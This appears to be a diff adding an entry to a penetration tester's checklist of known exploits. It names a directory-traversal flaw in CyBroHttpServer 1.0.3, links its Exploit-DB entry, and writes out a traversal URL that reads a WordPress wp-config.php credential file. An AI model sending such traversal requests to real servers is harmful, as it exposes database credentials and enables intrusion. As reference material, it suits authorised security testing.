@@ -1,0 +1,3 @@
+- Cybrotech CyBroHttpServer 1.0.3 - Directory Traversal
+	- [ ] https://www.exploit-db.com/exploits/45303
+	- [ ] `http://<Target-IP>:8081/..\..\..\..\xampp\htdocs\blog\wp-config.php`
